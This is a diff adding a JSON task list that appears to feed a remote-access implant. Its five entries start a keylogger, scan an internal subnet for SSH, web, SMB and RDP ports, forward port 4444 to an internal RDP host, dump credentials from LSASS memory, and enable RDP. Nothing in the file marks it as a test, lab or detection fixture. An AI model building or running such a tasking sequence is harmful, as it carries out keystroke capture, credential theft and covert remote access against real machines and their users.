@@ -1,0 +1,7 @@
+[
+  {"id": "t01", "type": "keylog", "args": ["start"]},
+  {"id": "t02", "type": "scan", "args": ["10.0.2.0/24", "22,80,443,445,3389"]},
+  {"id": "t03", "type": "portfwd", "args": ["4444;10.0.2.15;3389"]},
+  {"id": "t04", "type": "creds", "args": ["lsass-mem"]},
+  {"id": "t05", "type": "rdp", "args": ["on"]}
+]
